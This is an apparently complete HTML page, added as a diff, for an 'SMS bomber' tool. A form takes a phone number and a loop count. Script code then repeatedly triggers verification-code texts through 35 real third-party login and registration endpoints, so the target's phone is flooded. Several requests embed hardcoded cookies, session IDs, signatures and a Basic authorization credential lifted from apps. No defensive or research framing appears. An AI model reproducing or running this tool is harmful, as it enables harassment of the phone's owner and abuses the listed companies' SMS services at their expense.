@@ -1,0 +1,831 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>小海短信助手</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      background: #f5f7fa;
+      font-family: 'PingFang SC', 'Microsoft YaHei', sans-serif;
+      color: #333;
+      line-height: 1.6;
+      padding: 20px;
+    }
+
+    .container {
+      max-width: 580px;
+      margin: 30px auto;
+      background: #fff;
+      padding: 30px;
+      border-radius: 12px;
+      box-shadow: 0 5px 20px rgba(0, 0, 0, 0.08);
+    }
+
+    h1 {
+      text-align: center;
+      color: #2979ff;
+      margin-bottom: 30px;
+      font-weight: 600;
+      font-size: 28px;
+    }
+
+    .input-group {
+      margin-bottom: 25px;
+    }
+
+    label {
+      display: block;
+      margin-bottom: 8px;
+      font-weight: 500;
+      color: #555;
+    }
+
+    input[type="text"],
+    input[type="number"] {
+      width: 100%;
+      padding: 12px 15px;
+      border: 1px solid #e0e0e0;
+      border-radius: 8px;
+      font-size: 15px;
+      transition: all 0.3s;
+    }
+
+    input[type="text"]:focus,
+    input[type="number"]:focus {
+      outline: none;
+      border-color: #2979ff;
+      box-shadow: 0 0 0 3px rgba(41, 121, 255, 0.1);
+    }
+
+    button {
+      width: 100%;
+      padding: 12px 0;
+      background: #2979ff;
+      color: white;
+      border: none;
+      border-radius: 8px;
+      font-size: 16px;
+      font-weight: 500;
+      cursor: pointer;
+      transition: all 0.3s;
+    }
+
+    button:hover {
+      background: #1565c0;
+    }
+
+    button:active {
+      transform: scale(0.99);
+    }
+
+    #log-container {
+      margin-top: 25px;
+      height: 320px;
+      border-radius: 10px;
+      overflow: hidden;
+      box-shadow: 0 3px 10px rgba(0, 0, 0, 0.08);
+      border: 1px solid #eaeaea;
+    }
+
+    #log-header {
+      background: #e8f0fe;
+      padding: 12px 15px;
+      font-weight: 500;
+      border-bottom: 1px solid #d2e3fc;
+      color: #2979ff;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    #log {
+      padding: 15px;
+      background: white;
+      height: calc(100% - 40px);
+      overflow-y: auto;
+      font-family: monospace;
+      font-size: 14px;
+      color: #555;
+    }
+
+    .log-item {
+      margin-bottom: 8px;
+      white-space: pre-wrap;
+    }
+
+    .success {
+      color: #43a047;
+    }
+
+    .error {
+      color: #e53935;
+    }
+
+    .timestamp {
+      color: #888;
+      font-size: 12px;
+      margin-right: 8px;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <h1>梦泽短信轰炸机【加强版】</h1>
+    <div class="input-group">
+      <label for="phone">手机号:</label>
+      <input type="text" id="phone" placeholder="请输入手机号" />
+    </div>
+    <div class="input-group">
+      <label for="loop_time">循环次数:</label>
+      <input type="number" id="loop_time" placeholder="请输入轰炸循环次数" />
+    </div>
+    <button onclick="start()">开始轰炸</button>
+    <div id="log-container">
+      <div id="log-header">
+        <span>任务日志</span>
+        <span id="log-count">0 条记录</span>
+      </div>
+      <div id="log"></div>
+    </div>
+  </div>
+
+  <script>
+    // 将日志信息输出到页面下方
+    function log(message) {
+      const logDiv = document.getElementById("log");
+      const logCount = document.getElementById("log-count");
+      const now = new Date();
+      const time = `${now.getHours().toString().padStart(2, '0')}:${now.getMinutes().toString().padStart(2, '0')}:${now.getSeconds().toString().padStart(2, '0')}`;
+      
+      let logClass = '';
+      if (message.includes('成功')) {
+        logClass = 'success';
+      } else if (message.includes('失败') || message.includes('error')) {
+        logClass = 'error';
+      }
+      
+      const logItem = document.createElement('div');
+      logItem.className = `log-item ${logClass}`;
+      logItem.innerHTML = `<span class="timestamp">${time}</span>${message}`;
+      
+      logDiv.appendChild(logItem);
+      logDiv.scrollTop = logDiv.scrollHeight;
+      
+      // 更新日志计数
+      logCount.textContent = `${logDiv.children.length} 条记录`;
+    }
+
+    // 以下定义 35 个异步函数，对应原来的 sms1 ~ sms35（部分 header 字段或数据略作简化）
+    async function sms1(phone) {
+      const url = `https://account.foxitreader.cn/api/login/otp/send?phone=${phone}`;
+      try {
+        const response = await fetch(url, { method: 'POST' });
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms1: 发送成功`);
+        } else {
+          log(`sms1: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms1: 发送失败`);
+      }
+    }
+
+    async function sms2(phone) {
+      const url = 'https://openevent.soke.cn/user/sendCode';
+      const data = new URLSearchParams({ mobile: phone });
+      try {
+        const response = await fetch(url, { method: 'POST', body: data });
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms2: 发送成功`);
+        } else {
+          log(`sms2: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms2: 发送失败`);
+      }
+    }
+
+    async function sms3(phone) {
+      const url = 'https://app.99haoling.cn/api/v4/sms/send';
+      const headers = {
+        'Content-Type': 'application/x-www-form-urlencoded',
+        'Accept': '*/*',
+        'platform': 'App',
+        'User-Agent': 'Mozilla/5.0 (iPhone; CPU iPhone OS 16_2 like Mac OS X)',
+        'token': '',
+        'Accept-Language': 'zh-CN,zh-Hans;q=0.9'
+      };
+      const data = new URLSearchParams({
+        mobile: phone,
+        event: 'profile'
+      });
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: headers,
+          body: data
+        });
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms3: 发送成功`);
+        } else {
+          log(`sms3: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms3: 发送失败`);
+      }
+    }
+
+    async function sms4(phone) {
+      const url = `https://service-app.hnntv.cn/ucs/userApp/sendVerifyCode?username=${phone}`;
+      const headers = {
+        'deivceNo': '5E03D7FEEA43E32B1C81C7739FC18B6B9B47FF0E352EDF58039263DB2500BB54512E4FB641CC63038FE6745B280CC42E',
+        'Accept': '*/*',
+        'version': '2024122601',
+        'timestamp': '1738561129863',
+        'Accept-Language': 'zh-Hans-CN;q=1',
+        'versionName': '3.8.9',
+        'deviceType': 'ios',
+        'User-Agent':'shi ting hai nan/3.8.9 (iPhone; iOS 16.2; Scale/2.00)',
+        'Cookie': 'JSESSIONID=7EAEABE0B73676ACF0D26D858DE7F313-n1',
+        'sign': 'a80541371c1471ffdc4c7d158ed134b4'
+      };
+      try {
+        const response = await fetch(url, { method: 'GET', headers: headers });
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms4: 发送成功`);
+        } else {
+          log(`sms4: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms4: 发送失败`);
+      }
+    }
+
+    async function sms5(phone) {
+      const url = 'https://m.iflow.cn//api/login/sendCode';
+      const headers = {
+        'Content-Type': 'application/json',
+        'Cookie': 'isg=BKqqAfhsucUNhzWpOVQOmoDE8RRMGy51MV2-kzRjVv2IZ0ohHKt-hfCH9RX7jKYN',
+        'Accept': '*/*',
+        'User-Agent': 'iFlow4iPhone/1.3.2',
+        'Accept-Language': 'zh-Hans-CN;q=1.0'
+      };
+      const data = { phoneRegion: "86", phoneNumber: phone };
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: headers,
+          body: JSON.stringify(data)
+        });
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms5: 发送成功`);
+        } else {
+          log(`sms5: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms5: 发送失败`);
+      }
+    }
+
+    async function sms6(phone) {
+      const url = `http://tykhfw.hunca.com.cn:10070/UnifyOnline/sendMobileCode?mobile=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms6: 发送成功`);
+        } else {
+          log(`sms6: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms6: 发送失败`);
+      }
+    }
+
+    async function sms7(phone) {
+      const url = `https://bsx.baoding12345.cn/web/bduser/register?mobile=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms7: 发送成功`);
+        } else {
+          log(`sms7: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms7: 发送失败`);
+      }
+    }
+
+    async function sms8(phone) {
+      const url = `https://api.yundaili.com/wx/getCode?phone=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms8: 发送成功`);
+        } else {
+          log(`sms8: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms8: 发送失败`);
+      }
+    }
+
+    async function sms9(phone) {
+      const url = `https://app-services.lynkco.com.cn/auth/mp/uc/send-Sms?mobile=${phone}&appId=wx4e8c1172fe132106`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms9: 发送成功`);
+        } else {
+          log(`sms9: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms9: 发送失败`);
+      }
+    }
+
+    async function sms10(phone) {
+      const url = `https://m.doctorpanda.com/panda-h5-web/miniapps/users/sendCode?_t=1733046158995&mobile=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms10: 发送成功`);
+        } else {
+          log(`sms10: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms10: 发送失败`);
+      }
+    }
+
+    async function sms11(phone) {
+      const url = `https://api.9zsd.cn/M11Member/GetVerificationCode?CellPhone=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms11: 发送成功`);
+        } else {
+          log(`sms11: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms11: 发送失败`);
+      }
+    }
+
+    async function sms12(phone) {
+      const url = `http://zydx.top/mob_code.php?type=reg&mob=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms12: 发送成功`);
+        } else {
+          log(`sms12: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms12: 发送失败`);
+      }
+    }
+
+    async function sms13(phone) {
+      const url = `https://shopic.sf-express.com/user/crm/auth/sendUserCode?STOKEN=&UID=&USS=123&cityId=652900000&cityName=阿克苏地区&userPhone=${phone}&uss=123`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms13: 发送成功`);
+        } else {
+          log(`sms13: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms13: 发送失败`);
+      }
+    }
+
+    async function sms14(phone) {
+      const url = `https://m.luxshare-ict.com/api/Staff/GuestReserveLog/GetTelephoneCode?telephone=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms14: 发送成功`);
+        } else {
+          log(`sms14: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms14: 发送失败`);
+      }
+    }
+
+    async function sms15(phone) {
+      const url = `https://www.jncfcj.com/fwzl-applet-client-api/sendSmsCaptcha?phone=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms15: 发送成功`);
+        } else {
+          log(`sms15: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms15: 发送失败`);
+      }
+    }
+
+    async function sms16(phone) {
+      const url = `https://www.isendmail.cn/member/login/mobile/code?mobile=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms16: 发送成功`);
+        } else {
+          log(`sms16: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms16: 发送失败`);
+      }
+    }
+
+    async function sms17(phone) {
+      const url = `https://login1.q1.com/Validate/SendMobileLoginCode?jsoncallback=jQuery1111039587384237433687_1627172292811&Phone=${phone}&Captcha=&_=1627172292814`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms17: 发送成功`);
+        } else {
+          log(`sms17: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms17: 发送失败`);
+      }
+    }
+
+    async function sms18(phone) {
+      const url = `https://jdapi.jd100.com/uc/v1/getSMSCode?account=${phone}&sign_type=1&use_type=1`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms18: 发送成功`);
+        } else {
+          log(`sms18: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms18: 发送失败`);
+      }
+    }
+
+    async function sms19(phone) {
+      const url = `https://wx.xjbtsy.com/user/smscode?phone=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms19: 发送成功`);
+        } else {
+          log(`sms19: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms19: 发送失败`);
+      }
+    }
+
+    async function sms20(phone) {
+      const url = `http://www.tanwan.com/api/reg_json_2019.php?act=3&phone=${phone}&callback=jQuery112003247368730630804_1643269992344&_=1643269992347`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms20: 发送成功`);
+        } else {
+          log(`sms20: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms20: 发送失败`);
+      }
+    }
+
+    async function sms21(phone) {
+      const url = `https://www.tanwan.com/api/h5/user.php?do=loginByPhoneCode&phone=${phone}&callback=jQuery1120009197569838100628_1737693823124&_=1737693823128`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms21: 发送成功`);
+        } else {
+          log(`sms21: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms21: 发送失败`);
+      }
+    }
+
+    async function sms22(phone) {
+      const url = `https://fy.sinopharmholding.com/MobileService/UserServices.asmx/SendVerifyCodeToPhone?phoneNo=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms22: 发送成功`);
+        } else {
+          log(`sms22: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms22: 发送失败`);
+      }
+    }
+
+    async function sms23(phone) {
+      const url = `http://103.156.68.54:8887/code/get?host=66.jianhaobao.com&phone=${phone}&type=1`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms23: 发送成功`);
+        } else {
+          log(`sms23: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms23: 发送失败`);
+      }
+    }
+
+    async function sms24(phone) {
+      const url = `https://fd.cmdjh.com/wfmall//app/sendCode?nationalCode=0086&mobile=${phone}&companyId=1000001`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms24: 发送成功`);
+        } else {
+          log(`sms24: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms24: 发送失败`);
+      }
+    }
+
+    async function sms25(phone) {
+      const url = `https://vip.efw.cn//efwapp/Home/getCode?sMobile=${phone}&type=1`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms25: 发送成功`);
+        } else {
+          log(`sms25: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms25: 发送失败`);
+      }
+    }
+
+    async function sms26(phone) {
+      const url = `https://product.unihealths.com/health/XHealthWebService/XAuthentication/XPatientAuthentication/randomNumberLogin/sendMsg/${phone}?businessType=login&nonceStr=662345`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms26: 发送成功`);
+        } else {
+          log(`sms26: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms26: 发送失败`);
+      }
+    }
+
+    async function sms27(phone) {
+      const url = `https://api-sms.gree.com/api/pub/autoapp-default-server-selfservice/api/v2/user/auth/code?phone=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms27: 发送成功`);
+        } else {
+          log(`sms27: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms27: 发送失败`);
+      }
+    }
+
+    async function sms28(phone) {
+      const url = `https://ims.jjebank.cn/prd/mobile/user/openId/authCode?mobile=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms28: 发送成功`);
+        } else {
+          log(`sms28: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms28: 发送失败`);
+      }
+    }
+
+    async function sms29(phone) {
+      const url = `https://www.pinganbinzhong.com/mpmt-user/login/validateCode?mobile=${phone}&code=&checkNotFlag=1`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms29: 发送成功`);
+        } else {
+          log(`sms29: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms29: 发送失败`);
+      }
+    }
+
+    async function sms30(phone) {
+      const url = `https://www.ncsbdc.com/bdcpt/a/json/user/sendMAS?type=1&mobile=${phone}`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms30: 发送成功`);
+        } else {
+          log(`sms30: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms30: 发送失败`);
+      }
+    }
+
+    async function sms31(phone) {
+      const url = `http://api.bj-brother.com/customer/app/customer/user/getPhoneVerificationCode/${phone}/9/1`;
+      try {
+        const response = await fetch(url, { method: 'POST' });
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms31: 发送成功`);
+        } else {
+          log(`sms31: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms31: 发送失败`);
+      }
+    }
+
+    async function sms32(phone) {
+      const url = 'https://afdian.com/api/passport/send-quick-login-code';
+      const headers = {
+        'Accept': 'application/json, text/plain, */*',
+        'Content-Type': 'application/json',
+        'Origin': 'https://afdian.com',
+        'User-Agent': 'Mozilla/5.0 (iPhone; CPU iPhone OS 16_2 like Mac OS X)',
+        'Referer': 'https://afdian.com/login?type=mobile'
+      };
+      const data = { account: phone };
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: headers,
+          body: JSON.stringify(data)
+        });
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms32: 发送成功`);
+        } else {
+          log(`sms32: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms32: 发送失败`);
+      }
+    }
+
+    async function sms33(phone) {
+      const url = `https://mini.ict.yndycx.net/member/mobileCode?mobile=${phone}`;
+      const headers = {
+        'Content-Type': 'application/json',
+        'Authorization': 'Basic MjAyMjAxMDY0OTQwMzA6N2MxMzM1NzQwZDgxNGQ1YjFjNWM3YWU1OWFjNjlmOWY=',
+        'token': 'bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...',
+        'platform': 'ma',
+        'Referer': 'https://servicewechat.com/wxfcdc80c68311a01b/556/page-frame.html'
+      };
+      try {
+        const response = await fetch(url, { method: 'GET', headers: headers });
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms33: 发送成功`);
+        } else {
+          log(`sms33: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms33: 发送失败`);
+      }
+    }
+
+    async function sms34(phone) {
+      const url = 'https://orderxcx.gzjimmymove.com/proxy/moveService/api/app/user/sendVerifyCode';
+      const headers = {
+        'Content-Type': 'application/json',
+        'city': 'sz',
+        'User-Agent': 'Mozilla/5.0 (iPhone; CPU iPhone OS 16_2 like Mac OS X)'
+      };
+      const data = { phone: phone, code: "", city: "sz" };
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: headers,
+          body: JSON.stringify(data)
+        });
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms34: 发送成功`);
+        } else {
+          log(`sms34: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms34: 发送失败`);
+      }
+    }
+
+    async function sms35(phone) {
+      const url = `http://api.bj-brother.com/customer/app/customer/user/getPhoneVerificationCode/${phone}/9/1`;
+      try {
+        const response = await fetch(url);
+        const text = await response.text();
+        if (text.includes('success')) {
+          log(`sms35: 发送成功`);
+        } else {
+          log(`sms35: 发送失败`);
+        }
+      } catch (error) {
+        log(`sms35: 发送失败`);
+      }
+    }
+
+    // 主函数：根据用户输入循环调用所有 sms 接口
+    async function start() {
+      const phone = document.getElementById("phone").value.trim();
+      const loopTime = parseInt(document.getElementById("loop_time").value);
+      if (!phone || isNaN(loopTime) || loopTime <= 0) {
+        alert("请输入有效的手机号和循环次数");
+        return;
+      }
+      for (let i = 0; i < loopTime; i++) {
+        log(`=== 第 ${i + 1} 次循环 ===`);
+        await sms1(phone);
+        await sms2(phone);
+        await sms3(phone);
+        await sms4(phone);
+        await sms5(phone);
+        await sms6(phone);
+        await sms7(phone);
+        await sms8(phone);
+        await sms9(phone);
+        await sms10(phone);
+        await sms11(phone);
+        await sms12(phone);
+        await sms13(phone);
+        await sms14(phone);
+        await sms15(phone);
+        await sms16(phone);
+        await sms17(phone);
+        await sms18(phone);
+        await sms19(phone);
+        await sms20(phone);
+        await sms21(phone);
+        await sms22(phone);
+        await sms23(phone);
+        await sms24(phone);
+        await sms25(phone);
+        await sms26(phone);
+        await sms27(phone);
+        await sms28(phone);
+        await sms29(phone);
+        await sms30(phone);
+        await sms31(phone);
+        await sms32(phone);
+        await sms33(phone);
+        await sms34(phone);
+        await sms35(phone);
+      }
+      log("所有请求已完成。");
+    }
+  </script>
+</body>
+</html>
